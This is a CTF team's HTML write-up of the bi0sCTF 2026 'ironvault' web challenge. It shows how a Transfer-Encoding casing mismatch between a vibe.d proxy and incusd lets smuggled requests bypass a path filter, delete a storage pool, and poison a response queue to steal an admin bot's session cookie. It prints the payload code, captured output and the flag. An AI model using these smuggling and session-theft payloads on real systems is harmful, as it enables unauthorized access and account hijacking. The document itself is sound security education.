@@ -1,0 +1,422 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>ironvault · bi0sCTF 2026 writeup · NxT_CTFs</title>
+<meta name="description" content="One framing disagreement between two HTTP parsers. The vibe.d proxy blocks /1.0 paths but never inspects the body; a chunked request whose Transfer-Encoding reads CHUNKED is decoded by vibe.d yet forwarded verbatim to incusd, smuggling a second request that reaches the forbidden Incus API and the vault." />
+<meta name="color-scheme" content="light dark" />
+<link rel="icon" href="../images/brand/logo-96.webp" type="image/webp" />
+<link rel="canonical" href="https://happycppd.github.io/NxTWebsite/writeups/ironvault.html">
+<meta property="og:site_name" content="NxT_CTFs">
+<meta property="og:type" content="website">
+<meta property="og:title" content="ironvault · bi0sCTF 2026 writeup · NxT_CTFs">
+<meta property="og:description" content="One framing disagreement between two HTTP parsers. The vibe.d proxy blocks /1.0 paths but never inspects the body; a chunked request whose Transfer-Encoding reads CHUNKED is decoded by vibe.d yet forwarded verbatim to incusd, smuggling a second request that reaches the forbidden Incus API and the vault.">
+<meta property="og:url" content="https://happycppd.github.io/NxTWebsite/writeups/ironvault.html">
+<meta property="og:image" content="https://happycppd.github.io/NxTWebsite/images/brand/logo-v2.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="preload" href="../fonts/atkinson-next-400-latin.woff2" as="font" type="font/woff2" crossorigin />
+<link rel="stylesheet" href="../css/fonts.css?v=aff0b62d" />
+<link rel="stylesheet" href="../css/base.css?v=5cd8b2cd" />
+<link rel="stylesheet" href="../css/components.css?v=9facc322" />
+<link rel="stylesheet" href="../css/pages.css?v=6cd80d54" />
+<script>document.documentElement.classList.add('js');</script>
+
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+
+<header class="top">
+  <div class="wrap">
+    <a class="brand" href="../index.html"><img src="../images/brand/logo-96.webp" alt="" width="34" height="34" />NxT_CTFs</a>
+    <nav aria-label="Main">
+      <ul>
+        <li><a href="../writeups.html" aria-current="page">Writeups</a></li>
+        <li><a href="../events/index.html">Events</a></li>
+        <li><a href="../index.html#team">Team</a></li>
+      </ul>
+    </nav>
+  </div>
+</header>
+
+<main class="page-main" id="main">
+  <div class="wrap">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../writeups.html">Writeups</a><span aria-hidden="true">&nbsp;/&nbsp;</span><a href="../events/bi0sctf-2026.html">bi0sCTF 2026</a><span aria-hidden="true">&nbsp;/&nbsp;</span><span>ironvault</span></nav>
+  <div class="wu" id="wu" data-level="hints" style="margin-top:20px">
+    <article class="wu-main">
+      <header class="wu-head">
+        <h1>ironvault</h1>
+        <p class="wu-deck">Transfer-Encoding desync between a vibe.d proxy and incusd</p>
+        <dl class="facts">
+          <div><dt>Event</dt><dd><a href="../events/bi0sctf-2026.html">bi0sCTF 2026</a></dd></div>
+          <div><dt>Category</dt><dd>Web</dd></div>
+          <div><dt>Difficulty</dt><dd>Hard for us<span class="meta" title="A request-smuggling parser disagreement (Transfer-Encoding: CHUNKED) between the vibe.d proxy and incusd, then driving the Incus API past the proxy's path filter.">Rated by team</span></dd></div>
+          
+        </dl>
+        <section class="chall" aria-labelledby="chall-h">
+          <h2 class="sech" id="chall-h">The challenge</h2>
+          <div class="chall-desc"><p>🔒🤫</p>
+</div>
+          <dl class="chall-facts"><div><dt>Author</dt><dd>._switch_</dd></div><div class="chall-files"><dt>File</dt><dd><ul><li><code>ironvault.zip</code></li></ul></dd></div><div><dt>Instance</dt><dd>Live instance<span class="meta">Offline since the event ended</span></dd></div></dl>
+        </section>
+      </header>
+
+      <section class="tldr" id="tldr" aria-labelledby="tldr-h" data-spoil="solution">
+        <h2 class="sech" id="tldr-h">TL;DR</h2>
+        <p>One framing disagreement between two HTTP parsers. The vibe.d proxy blocks /1.0 paths but never inspects the body; a chunked request whose Transfer-Encoding reads CHUNKED is decoded by vibe.d yet forwarded verbatim to incusd, smuggling a second request that reaches the forbidden Incus API and the vault.</p>
+      </section>
+
+      <div class="locked" id="wuLock" hidden><span>The walkthrough is hidden in challenge mode.</span><button class="btn btn-ghost btn-sm" type="button">Show the walkthrough</button></div>
+
+      
+
+      <div class="prose" id="wuBody" data-spoil="solution">
+<p><strong>Stack:</strong> a vibe.d (D) reverse proxy in front of three containers: a Node/Express console
+(<code>app</code>), an Incus storage daemon reached over <code>bridge.py</code> on <code>incusd:18443</code>, and a Puppeteer
+&quot;admin bot&quot;. 31 teams solved it.</p>
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p>The whole challenge is one framing disagreement between two HTTP parsers. The vibe.d proxy is
+the only thing standing between the internet and the Incus API: it forbids any path that
+starts with <code>/1.0</code> and rewrites <code>/vault/…</code> requests before handing them to incusd. It never
+looks inside the request <em>body</em>. If I send a chunked request whose <code>Transfer-Encoding</code> value
+is spelled <code>CHUNKED</code> instead of <code>chunked</code>, the vibe.d server still decodes the body, but the
+proxy then forwards that body verbatim, still labelled chunked, without re-encoding it. incusd
+re-parses it as chunked, the leading zero chunk ends the outer request early, and everything
+after it is read as a second request on the same pooled connection. That second request arrives
+at incusd as the trusted root client, with the <code>/1.0</code> guard bypassed. I used the primitive
+twice: first to <em>write</em> to incusd and destroy the app&#39;s seal file, then against the proxy-to-app
+connection to poison a response queue and steal the admin bot&#39;s session.</p>
+<h2 id="solution-exploit"><a class="wu-anchor" href="#solution-exploit" aria-hidden="true">#</a>Solution / Exploit</h2>
+<h3 id="step-1-the-desync"><a class="wu-anchor" href="#step-1-the-desync" aria-hidden="true">#</a>Step 1 - the desync</h3>
+<p>The guard is a path check on the outer request, in <code>work/src/proxy/source/app.d</code>:</p>
+<figure class="wu-code wu-code-output" data-lines="12">
+      <figcaption>
+        
+        <span class="wu-code-lang">d</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-d">if (path.startsWith(&quot;/1.0&quot;) || path.startsWith(&quot;//1.0&quot;)) {
+    res.statusCode = HTTPStatus.forbidden;
+    res.writeBody(&quot;forbidden&quot;, &quot;text/plain&quot;);
+    return;
+}
+...
+if (path.startsWith(&quot;/vault/&quot;)) {
+    if (req.method == HTTPMethod.GET || req.method == HTTPMethod.HEAD)
+        req.requestURI = path[&quot;/vault&quot;.length .. $];
+    toIncus(req, res);
+    return;
+}</code></pre>
+      
+    </figure><p>The reason it is bypassable is in how vibe.d&#39;s HTTP client re-encodes a body it has just
+decoded. It recognises the transfer coding only when the header value is the exact lowercase
+string <code>chunked</code>; on any other spelling it does not re-chunk, it passes the decoded bytes
+through as-is while the header still says chunked. The HTTP <em>server</em> side accepts any casing,
+so the incoming <code>Transfer-Encoding: CHUNKED</code> is decoded on entry and then forwarded raw.
+incusd, case-insensitive again, parses that raw body as chunked.</p>
+<p>So the smuggled request is stuffed after a zero chunk inside the body:</p>
+<figure class="wu-code" data-lines="9">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">_smuggled</span>(<span class="hljs-params">method, path, body</span>):</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    req = method + <span class="hljs-string">b&quot; &quot;</span> + path + <span class="hljs-string">b&quot; HTTP/1.1\r\nHost: incusd:18443\r\n&quot;</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">    <span class="hljs-keyword">if</span> body:</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">        req += <span class="hljs-string">b&quot;Content-Type: application/json\r\nContent-Length: %d\r\n&quot;</span> % <span class="hljs-built_in">len</span>(body)</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">    <span class="hljs-keyword">return</span> req + <span class="hljs-string">b&quot;Connection: keep-alive\r\n\r\n&quot;</span> + body</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">decoded = <span class="hljs-string">b&quot;0\r\n\r\n&quot;</span> + <span class="hljs-variable language_">self</span>._smuggled(method, path, body)</span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">payload = (<span class="hljs-string">b&quot;GET /vault/1.0/instances HTTP/1.1\r\nHost: &quot;</span> + <span class="hljs-variable language_">self</span>._hdr +</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc">           <span class="hljs-string">b&quot;\r\nTransfer-Encoding: CHUNKED\r\n\r\n&quot;</span> + chunk(decoded))</span></span></code></pre>
+      
+    </figure><p>The outer request is a legitimate <code>GET /vault/1.0/instances</code>, which the proxy rewrites and
+forwards. The decoded body is <code>0\r\n\r\n</code> followed by the real request written with its full
+<code>/1.0/...</code> path, so nothing needs rewriting. incusd sees the zero chunk, closes request one,
+and treats the tail as a fresh pipelined request from the trusted client.</p>
+<h3 id="step-2-unseal-the-vault"><a class="wu-anchor" href="#step-2-unseal-the-vault" aria-hidden="true">#</a>Step 2 - unseal the vault</h3>
+<p>The app decides whether the flag is readable from the mere existence of a file
+(<code>work/src/app/server.js</code>):</p>
+<figure class="wu-code" data-lines="6">
+      <figcaption>
+        
+        <span class="wu-code-lang">js</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-js"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">function</span> <span class="hljs-title function_">isSealed</span>(<span class="hljs-params"></span>) {</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">  <span class="hljs-keyword">const</span> pool = fs.<span class="hljs-title function_">readFileSync</span>(<span class="hljs-variable constant_">POOL_NAME_FILE</span>, <span class="hljs-string">&quot;utf8&quot;</span>).<span class="hljs-title function_">trim</span>();   <span class="hljs-comment">// /var/lib/incus/pool-name</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">  <span class="hljs-keyword">const</span> root = <span class="hljs-string">`<span class="hljs-subst">${POOLS_DIR}</span>/<span class="hljs-subst">${pool}</span>`</span>;                            <span class="hljs-comment">// /var/lib/incus/storage-pools/&lt;pool&gt;</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">  <span class="hljs-keyword">if</span> (!fs.<span class="hljs-title function_">existsSync</span>(root)) <span class="hljs-keyword">return</span> <span class="hljs-literal">true</span>;</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">  <span class="hljs-keyword">return</span> fs.<span class="hljs-title function_">existsSync</span>(<span class="hljs-string">`<span class="hljs-subst">${root}</span>/custom-snapshots/.lock`</span>);</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">}</span></span></code></pre>
+      
+    </figure><p>The app container mounts the same <code>incus-data</code> volume as incusd, read-only. Read-only is
+enough: I do not need to write the <code>.lock</code> file, I only need incusd to delete the directory
+that contains it. Deleting the storage pool does exactly that, because the dir driver&#39;s pool
+delete <code>RemoveAll()</code>s the pool path. The incusd entrypoint creates the pool and the seal:</p>
+<figure class="wu-code" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-sh"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-built_in">mkdir</span> -p <span class="hljs-string">&quot;/var/lib/incus/storage-pools/<span class="hljs-variable">$POOL</span>/custom-snapshots&quot;</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-built_in">touch</span> <span class="hljs-string">&quot;/var/lib/incus/storage-pools/<span class="hljs-variable">$POOL</span>/custom-snapshots/.lock&quot;</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-built_in">printf</span> <span class="hljs-string">&#x27;%s&#x27;</span> <span class="hljs-string">&quot;<span class="hljs-variable">$POOL</span>&quot;</span> &gt; /var/lib/incus/pool-name</span></span></code></pre>
+      
+    </figure><p>Incus will not delete a pool that is still <code>used_by</code> anything, so the unseal is: delete every
+instance, delete every custom volume, clear the default profile&#39;s root disk device, then delete
+and recreate the pool.</p>
+<figure class="wu-code wu-code-output" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-text">[*] storage pool: pool-3f4b4ab126d1
+    - default profile devices cleared -&gt; {&quot;type&quot;:&quot;sync&quot;,&quot;status&quot;:&quot;Success&quot;,...}
+    - delete pool   -&gt; {&quot;type&quot;:&quot;sync&quot;,&quot;status&quot;:&quot;Success&quot;,...}
+    - recreate pool -&gt; {&quot;type&quot;:&quot;sync&quot;,&quot;status&quot;:&quot;Success&quot;,&quot;metadata&quot;:null}
+[*] &lt;pool&gt;/custom-snapshots/.lock removed -&gt; vault unsealed</code></pre>
+      
+    </figure><p>I confirmed it non-destructively through a second app route. <code>/admin/flag?prefix=</code> sets an
+<code>ETag</code> only when <code>!isSealed() &amp;&amp; flagText() &gt;= prefix</code>, so the presence of the ETag is a
+read-only seal <button type="button" class="wu-gloss" data-def="In an exploit, anything that answers a single yes/no question about hidden state, one query at a time.">oracle</button>:</p>
+<figure class="wu-code" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">js</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-js"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">if</span> (!<span class="hljs-title function_">isSealed</span>() &amp;&amp; <span class="hljs-title function_">flagText</span>() &gt;= prefix) {</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    res.<span class="hljs-title function_">set</span>(<span class="hljs-string">&quot;ETag&quot;</span>, tag);</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">}</span></span></code></pre>
+      
+    </figure><h3 id="step-3-steal-the-admin-bot39s-session"><a class="wu-anchor" href="#step-3-steal-the-admin-bot39s-session" aria-hidden="true">#</a>Step 3 - steal the admin bot&#39;s session</h3>
+<p><code>/flag</code> needs the admin session, and the admin password is a random secret written to
+<code>/run/ironvault/bot-pass</code>, shared only with the bot container. So I let the bot log itself in
+and take the cookie.</p>
+<p>The same desync, aimed at the proxy-to-app connection instead of the proxy-to-incus one, leaves
+one orphaned response buffered on the pooled upstream socket. From then on the response queue
+is one deep, so every request I make is answered with the <em>previous</em> request&#39;s response. The
+bot logs in with <code>POST /login</code> and gets <code>302 -&gt; /admin/flag</code> plus <code>Set-Cookie: connect.sid=…</code>.
+If my poison payload&#39;s smuggled request is <code>GET /login</code>, then once the bot&#39;s login POST goes
+through, its <code>302 + Set-Cookie</code> response comes back to one of my polls.</p>
+<figure class="wu-code" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">poison</span>(<span class="hljs-params">self</span>):</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    smuggled = (<span class="hljs-string">b&quot;GET /login HTTP/1.1\r\nHost: vault.test\r\n&quot;</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">                <span class="hljs-string">b&quot;Connection: keep-alive\r\n\r\n&quot;</span>)</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">    payload = (<span class="hljs-string">b&quot;GET /healthz HTTP/1.1\r\nHost: &quot;</span> + <span class="hljs-variable language_">self</span>._hdr +</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">               <span class="hljs-string">b&quot;\r\nTransfer-Encoding: CHUNKED\r\n\r\n&quot;</span> + chunk(<span class="hljs-string">b&quot;0\r\n\r\n&quot;</span> + smuggled))</span></span></code></pre>
+      
+    </figure><p>The live harvest, cookie intact:</p>
+<figure class="wu-code wu-code-output" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-8" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-8"><code class="language-text">*** COOKIE: connect.sid=s%3AgWJMKgs02pV43tvOZPnjexT6fP6t4aFf.kv%2BToaVChpOMJFmw5XK8kVdtpRfL95bPsm0N8ky5HUo
+*** RAW: HTTP/1.1 302 Found ... Location: /admin/flag ...
+         Set-Cookie: connect.sid=s%3AgWJMKgs02pV43tvOZPnjexT6fP6t4aFf...; Domain=vault.test; Path=/; HttpOnly; SameSite=Lax</code></pre>
+      
+    </figure><p>Every poll is itself a <code>GET /login</code>. That detail matters and I explain why under the dead ends
+below: it keeps handing the bot a login form whether the browser launch is fast or slow.</p>
+<h3 id="step-4-read-the-flag"><a class="wu-anchor" href="#step-4-read-the-flag" aria-hidden="true">#</a>Step 4 - read the flag</h3>
+<p><code>GET /flag</code> with the stolen cookie returns <code>process.env.FLAG</code> once unsealed:</p>
+<figure class="wu-code wu-code-output" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-9" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-9"><code class="language-text">HTTP/1.1 200 OK
+Content-Type: text/plain; charset=utf-8
+Content-Length: 33
+
+bi0sctf{…}}</code></pre>
+      
+    </figure><h2 id="flags"><a class="wu-anchor" href="#flags" aria-hidden="true">#</a>Flag(s)</h2>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-10" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-10"><code class="language-text">bi0sctf{…}</code></pre>
+      
+    </figure><p>The server body is actually <code>bi0sctf{…}}</code> - 33 bytes ending in two
+closing braces. The registered flag is the single-brace form. The exploit&#39;s regex
+<code>bi0sctf\{[^}\s]*\}</code> stops at the first <code>}</code> and yields the accepted string. Worth checking the
+raw bytes before submitting; a naive copy off the screen grabs the stray brace.</p>
+<h2 id="notes-pitfalls"><a class="wu-anchor" href="#notes-pitfalls" aria-hidden="true">#</a>Notes / Pitfalls</h2>
+<p><strong>The unseal almost went down four wrong paths.</strong> Each one &quot;should&quot; have worked and did not:</p>
+<ul>
+<li>Bind-mounting the seal directory into a running instance. Incus happily accepts a disk device
+with an absolute <code>source</code>, so <code>POST /1.0/instances/&lt;n&gt;</code> with a device pointing at
+<code>&lt;pool&gt;/custom-snapshots</code> returns Success. But the deployment runs incusd unprivileged (no
+<code>privileged: true</code> or <code>cap-add</code> in <code>docker-compose.yml</code>), so instance start answers
+<code>501 not implemented</code> and the container never comes up, which means <code>/mnt/snap/.lock</code> is
+unreachable through the instance file API.</li>
+<li>Adopting <code>custom-snapshots</code> itself as a pool <code>source</code>, so a pool delete removes just that
+directory. The pool-source guard is bypassable (<code>/proc/self/root/var/lib/incus/...</code> is not a
+literal prefix match, so the &quot;is within the Incus directory&quot; check does not fire), but
+adoption also requires the source to be an existing <em>empty</em> directory, and <code>custom-snapshots</code>
+always contains <code>.lock</code>, so it fails with &quot;isn&#39;t empty&quot;. A file source fails differently
+(<code>readdirent ... not a directory</code>), and <code>PUT /1.0/storage-pools/&lt;p&gt;</code> refuses to change the
+source unless the pool is pending.</li>
+<li>Putting <code>source</code> in a custom volume config. The dir driver rejects the key outright.</li>
+<li>Symlink or <code>..</code> escapes from the instance/volume file APIs. Those are chrooted through
+securejoin, so they never reach <code>/var/lib/incus</code>.</li>
+</ul>
+<p><strong>Two timing traps made the session theft fail the first time.</strong> Polling too early steals the
+bot&#39;s own login page: the bot reaches <code>GET /login</code> roughly 150-300 ms after <code>/report</code>, and any
+request of mine in that window eats the orphaned login page, so the bot finds no
+<code>input[name=&quot;username&quot;]</code> and never logs in at all. Poisoning twice in a row eats the cookie,
+because the second poison consumes the queued <code>302 + Set-Cookie</code> response and throws it away.
+Making every poll a <code>GET /login</code> fixes both: the bot&#39;s own login request always finds a form,
+the pooled connection stays warm past the app&#39;s ~5 s idle drop, and the one <code>302 + Set-Cookie</code>
+response can only land on a poll that scans for it.</p>
+<p><strong>The visitor URL handed to the bot has to be dead.</strong> I pointed it at <code>http://127.0.0.1:81/</code>.
+Anything that page fetched from the app, even a favicon, would consume the queued login response
+before I could read it. The bot also has a single global <code>busy</code> lock with <code>BOT_TIMEOUT</code> at 900 s,
+so there is effectively one visit per 15 minutes and the harvest has to complete on the first
+one.</p>
+<p><strong>The <code>/report</code> route answers with the proxy&#39;s own chunked framing.</strong> The <code>/report -&gt; 202 Accepted</code> reply came back headed <code>Transfer-Encoding: …</code>, which is just the proxy&#39;s transport;
+it is not something the app said.</p>
+<h2 id="artifacts-in-this-folder"><a class="wu-anchor" href="#artifacts-in-this-folder" aria-hidden="true">#</a>Artifacts in this folder</h2>
+<table>
+<thead>
+<tr>
+<th>Path</th>
+<th>What</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>work/exploit.py</code></td>
+<td>One-shot exploit: unseal, session theft, flag read (stdlib only)</td>
+</tr>
+<tr>
+<td><code>work/hunt.py</code></td>
+<td>Logged live harvest of the bot session</td>
+</tr>
+<tr>
+<td><code>work/oracle.py</code></td>
+<td>Independent confirmation of the flag via the <code>/admin/flag</code> ETag oracle</td>
+</tr>
+<tr>
+<td><code>work/src/proxy/source/app.d</code></td>
+<td>Shipped vibe.d proxy source (the desync lives here)</td>
+</tr>
+<tr>
+<td><code>work/src/app/server.js</code></td>
+<td>Console: seal logic, <code>/login</code>, <code>/flag</code>, <code>/admin/flag</code></td>
+</tr>
+<tr>
+<td><code>work/src/incus/bridge.py</code>, <code>work/src/incus/entrypoint.sh</code></td>
+<td>TCP-to-unix bridge and the pool/seal setup</td>
+</tr>
+<tr>
+<td><code>work/src/bot/bot.js</code></td>
+<td>Puppeteer bot: fresh browser, <code>POST /login</code>, then visits the reported URL</td>
+</tr>
+<tr>
+<td><code>work/flag_live_raw_http.bin</code></td>
+<td>Raw <code>200</code> response bytes carrying the flag</td>
+</tr>
+<tr>
+<td><code>work/local/</code></td>
+<td>Local test scripts: framing probes, fake-incus capture, per-step checks</td>
+</tr>
+<tr>
+<td><code>challenge.json</code>, <code>chall-info.txt</code></td>
+<td>Platform metadata</td>
+</tr>
+</tbody></table>
+<p>The <code>work/src/.env</code> placeholder <code>bi0sctf{fake_flag_for_testing}</code> is a local value, not a
+submission flag; the real flag only exists in a running instance&#39;s environment.</p>
+
+      </div>
+
+      <section class="flagbox" id="flag-sec" aria-labelledby="flag-h">
+        <h2 class="sech" id="flag-h">Flag</h2>
+        <p class="muted small">Hidden until you ask for it, so reading the writeup does not spoil the answer.</p>
+        <div class="flagrow">
+          <button class="btn btn-primary" type="button" id="reveal">Reveal flag</button>
+          <code class="flagval" id="flagval" hidden>bi0sctf{ironman_returns_in_dday}</code>
+          <button class="btn btn-ghost" type="button" id="copy" hidden>Copy flag</button>
+        </div>
+        <details class="flag-fallback"><summary>Show the flag</summary><code class="flagval">bi0sctf{ironman_returns_in_dday}</code></details>
+      </section>
+
+      <section class="related" aria-labelledby="rel-h">
+          <h2 class="sech" id="rel-h">Related writeups</h2>
+          <div class="frame"><ul class="wlist">
+            <li><a href="stillwell-estates.html"><span class="wt">Stillwell Estates</span><span class="ws">Absolute-path read through path.resolve</span><span class="wb">The import preview reads a listing's document filename and only rejects the literal &quot;..&quot;. path.resolve drops the base directory when the name is absolute, so /proc/self/environ leaks the flag the server deleted from process.env after startup.</span><span class="wm">Web, HICyberCon CTF 2026</span></a></li>
+            <li><a href="kumir-behind-the-wall.html"><span class="wt">KuMir Behind the Wall</span><span class="ws">SSRF through an avatar URL</span><span class="wb">Forum breadcrumbs point at an internal checker API. The avatar URL field fetches server-side, so a wrong answer submitted through it makes the checker report the expected answer, which is the flag.</span><span class="wm">Web, SolarCTF 2026</span></a></li>
+            <li><a href="hold-your-horses.html"><span class="wt">Hold Your Horses</span><span class="ws">TOCTOU on a withheld request body</span><span class="wb">An axum middleware checks the race timer against the request head; withhold the bet body, let the race run, then send it to bet on a horse you can already see winning.</span><span class="wm">Web, platypwnies 2026</span></a></li>
+          </ul></div>
+        </section>
+      <nav class="pn" aria-label="More from bi0sCTF 2026">
+          <a href="never-trust.html"><span>Previous</span><b>Never Trust</b></a>
+          <a href="board-of-directors.html"><span>Next</span><b>Board of Directors</b></a>
+        </nav>
+    </article>
+
+    <aside class="rail" aria-label="Writeup tools">
+      <div class="rail-box spoil-box">
+        <fieldset class="spoil">
+          <legend>How much to show</legend>
+          <div class="seg">
+            <label><input type="radio" name="lvl" value="none">None</label>
+            <label><input type="radio" name="lvl" value="hints" checked>Hints</label>
+            <label><input type="radio" name="lvl" value="all">Everything</label>
+          </div>
+          <p class="meta" id="lvlHelp" aria-live="polite"></p>
+        </fieldset>
+      </div>
+      <nav class="rail-box tocbox" aria-labelledby="toc-h">
+        <h2 id="toc-h">On this page</h2>
+        <ul class="toc">
+            <li><a href="#tldr">TL;DR</a></li>
+            <li><a href="#summary">Summary</a></li>
+            <li><a href="#solution-exploit">Solution / Exploit</a></li>
+            <li><a href="#flags">Flag(s)</a></li>
+            <li><a href="#notes-pitfalls">Notes / Pitfalls</a></li>
+            <li><a href="#artifacts-in-this-folder">Artifacts in this folder</a></li>
+            <li><a href="#flag-sec">Flag</a></li>
+          </ul>
+      </nav>
+    </aside>
+  </div>
+  </div>
+</main>
+
+<footer class="foot">
+  <div class="wrap">
+    <div>
+      <a href="../index.html" class="foot-brand"><img src="../images/brand/logo-96.webp" alt="" width="28" height="28" />NxT_CTFs</a>
+      <p>A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="foot-links">
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+    <div class="foot-bottom">
+      <span>&copy; 2026 NxT_CTFs. Break things. Capture flags.</span>
+      
+    </div>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=e6b95de2" defer></script>
+<script src="../js/writeup.js?v=6e543b59" defer></script>
+</body>
+</html>
